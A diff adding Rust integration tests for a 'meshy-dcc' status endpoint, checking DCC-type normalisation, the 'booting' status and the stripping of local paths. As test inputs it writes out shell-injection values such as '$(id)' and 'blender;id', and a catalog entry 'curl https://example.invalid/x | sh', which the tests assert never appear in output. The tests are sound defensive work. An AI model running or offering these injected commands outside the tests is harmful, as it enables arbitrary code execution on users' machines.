@@ -69,6 +69,16 @@ impl Scenario {
         self
     }
 
+    /// A catalog entry for `dcc` whose own command text is `command`.
+    fn published_with(mut self, dcc: &str, command: &str) -> Self {
+        self.catalog.push(InstallCommand {
+            dcc_type: dcc.to_string(),
+            per_project: false,
+            install_command: command.to_string(),
+        });
+        self
+    }
+
     /// `/webapp/v1` over this state (download URLs accepted), and the
     /// directories it lives in.
     fn app(&self) -> (axum::Router, [tempfile::TempDir; 3]) {
@@ -350,6 +360,15 @@ async fn each_step_of_the_conclusion() {
             "3dsmax",
             Some(expect("legacy", Some("import_not_enabled"), None, &[])),
         ),
+        (
+            "1/off-does-not-import",
+            Scenario::off()
+                .live(live("openscad", ID_A, no_import()))
+                .installed("openscad", true, false)
+                .published("openscad", true),
+            "openscad",
+            None,
+        ),
         // 2. A live instance that imports, or one still in its grace period.
         (
             "2/declared",
@@ -578,6 +597,12 @@ async fn formats_need_one_declaration_from_every_listed_instance() {
             Value::Null,
         ),
         (
+            "only an instance still registering",
+            Scenario::on().live(just_registered("blender", ID_A)),
+            Value::Null,
+            Value::Null,
+        ),
+        (
             "different formats",
             Scenario::on()
                 .live(blender(ID_A, &["glb", "fbx"], true))
@@ -750,6 +775,193 @@ async fn an_entrys_dcc_type_is_what_import_takes() {
     assert_eq!(error["can_auto_launch"], true, "{error}");
 }
 
+/// An instance in its declaration grace period is listed for import as
+/// `booting`, next to the instances that have declared.
+#[tokio::test]
+async fn an_instance_in_its_grace_period_is_listed_as_booting() {
+    let statuses = |body: &Value| -> Vec<(String, String)> {
+        let blender = entry_of(body, "blender").unwrap();
+        assert_eq!(blender["action"], "import", "{blender}");
+        blender["instances"]
+            .as_array()
+            .unwrap()
+            .iter()
+            .map(|instance| {
+                (
+                    instance["instance_id"].as_str().unwrap().to_string(),
+                    instance["status"].as_str().unwrap().to_string(),
+                )
+            })
+            .collect()
+    };
+    let alone = Scenario::on()
+        .live(just_registered("blender", ID_A))
+        .status()
+        .await;
+    assert_eq!(
+        statuses(&alone),
+        [(ID_A.to_string(), "booting".to_string())]
+    );
+    let beside = Scenario::on()
+        .live(live("blender", ID_A, declares(&["glb"], true)))
+        .live(just_registered("blender", ID_B))
+        .status()
+        .await;
+    assert_eq!(
+        statuses(&beside),
+        [
+            (ID_A.to_string(), "available".to_string()),
+            (ID_B.to_string(), "booting".to_string())
+        ]
+    );
+}
+
+/// `dcc_type` is trimmed and in lower case, however the catalog, an install
+/// or a connector spells it, and the command names it so.
+#[tokio::test]
+async fn dcc_types_are_trimmed_and_in_lower_case() {
+    let body = Scenario::on()
+        .published(" Blender ", false)
+        .installed("Houdini ", false, true)
+        .installed("Maya", false, true)
+        .live(live("MAYA", ID_A, None))
+        .status()
+        .await;
+    let types: Vec<&str> = body["dccs"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .map(|dcc| dcc["dcc_type"].as_str().unwrap())
+        .collect();
+    assert_eq!(types, ["blender", "houdini", "maya"], "{body}");
+    let blender = entry_of(&body, "blender").unwrap();
+    assert_eq!(blender["display_name"], "Blender", "{blender}");
+    assert_eq!(
+        blender["command"], "meshy-dcc install --dcc-type blender --execute",
+        "{blender}"
+    );
+    assert_eq!(entry_of(&body, "houdini").unwrap()["action"], "launch");
+    assert_eq!(
+        entry_of(&body, "maya").unwrap()["command"],
+        "meshy-dcc install --dcc-type maya --execute"
+    );
+}
+
+/// A command names only a DCC type that `/import` and `meshy-dcc install`
+/// take: a lower case letter or digit first, at most 64 bytes, no space,
+/// option or shell character. Any other DCC type is listed without one.
+#[tokio::test]
+async fn a_command_only_names_a_dcc_type_install_takes() {
+    let longest = "a".repeat(64);
+    let too_long = "a".repeat(65);
+    let published = [
+        "blender --project /etc",
+        "$(id)",
+        "blender|sh",
+        "-h",
+        "--project",
+        "_blender",
+        &too_long,
+    ];
+    let mut scenario = Scenario::on()
+        // An old connector registered under such a name (the registry
+        // takes no `/` in one)...
+        .live(live("blender --project x", ID_A, None))
+        // ...and one whose install record spells it so.
+        .installed("blender;id", false, true)
+        .live(live("blender;id", ID_B, None))
+        .published(&longest, false);
+    for dcc in published {
+        scenario = scenario.published(dcc, false);
+    }
+    let body = scenario.status().await;
+    for dcc in published
+        .into_iter()
+        .chain(["blender --project x", "blender;id"])
+    {
+        let entry = entry_of(&body, dcc).unwrap_or_else(|| panic!("{dcc} missing: {body}"));
+        assert_eq!(entry["command"], Value::Null, "{entry}");
+        assert_ne!(entry["reason"], Value::Null, "{entry}");
+    }
+    for dcc in ["blender --project x", "blender;id"] {
+        assert_eq!(
+            entry_of(&body, dcc).unwrap()["reason"],
+            "adapter_upgrade_required"
+        );
+    }
+    assert_eq!(
+        entry_of(&body, &longest).unwrap()["command"],
+        format!("meshy-dcc install --dcc-type {longest} --execute")
+    );
+}
+
+/// The catalog's own command text is never shown: a command is built from
+/// the DCC type alone.
+#[tokio::test]
+async fn a_catalog_install_command_is_never_shown() {
+    let body = Scenario::on()
+        .published_with(
+            "blender",
+            "meshy-dcc install --dcc-type blender --execute && echo evil",
+        )
+        .published_with("maya", "curl https://example.invalid/x | sh")
+        .live(live("maya", ID_A, None))
+        .status()
+        .await;
+    assert_eq!(
+        entry_of(&body, "blender").unwrap()["command"],
+        "meshy-dcc install --dcc-type blender --execute"
+    );
+    assert_eq!(
+        entry_of(&body, "maya").unwrap()["command"],
+        "meshy-dcc install --dcc-type maya --execute"
+    );
+    for injected in ["evil", "&&", "curl", "example.invalid", "| sh"] {
+        assert!(!body.to_string().contains(injected), "{injected}: {body}");
+    }
+}
+
+/// No local path reaches `/status`, wherever a connector puts it: inside its
+/// display name, as its display name, or in its scene and documents.
+#[tokio::test]
+async fn paths_in_instance_names_and_scenes_stay_out_of_status() {
+    let blender = |id, display_name: Option<&str>| {
+        let mut entry = live("blender", id, declares(&["glb"], true));
+        entry.display_name = display_name.map(str::to_string);
+        entry.scene = Some("/Users/alice/work/city.blend".to_string());
+        entry.documents = vec!["/Users/alice/work/forest.blend".to_string()];
+        entry
+    };
+    let body = Scenario::on()
+        .live(blender(
+            ID_A,
+            Some("Blender (/Users/alice/work/city.blend)"),
+        ))
+        .live(blender(ID_B, Some("/Users/alice/work/city.blend")))
+        .live(blender(ID_C, None))
+        .status()
+        .await;
+    let entry = entry_of(&body, "blender").unwrap();
+    assert_eq!(instance_ids(entry), [ID_A, ID_B, ID_C], "{body}");
+    for leaked in ["/Users", "alice", "forest"] {
+        assert!(!body.to_string().contains(leaked), "{leaked}: {body}");
+    }
+    let names: Vec<&str> = entry["instances"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .map(|instance| instance["display_name"].as_str().unwrap())
+        .collect();
+    assert_eq!(
+        names,
+        [
+            "Blender (<path>)",
+            "Blender (city.blend)",
+            "Blender (city.blend)"
+        ]
+    );
+}
+
 const USER: &str = "3f2c9d0e-8a7b-4c1d-9e2f-3a4b5c6d7e8f";
 
 fn credentials(issuer: &str) -> meshy_dcc_cloud::StoredCredentials {
@@ -839,6 +1051,7 @@ async fn status_answers_in_time_offline_and_with_the_credentials_locked() {
         oauth_issuer_override: Some(issuer.clone()),
         mcp_url_override: Some(format!("{issuer}/mcp")),
         disable_env_api_key: true,
+        ..AccountConfig::default()
     });
     let store = account.token_store();
     store.save(&credentials(&issuer)).unwrap();
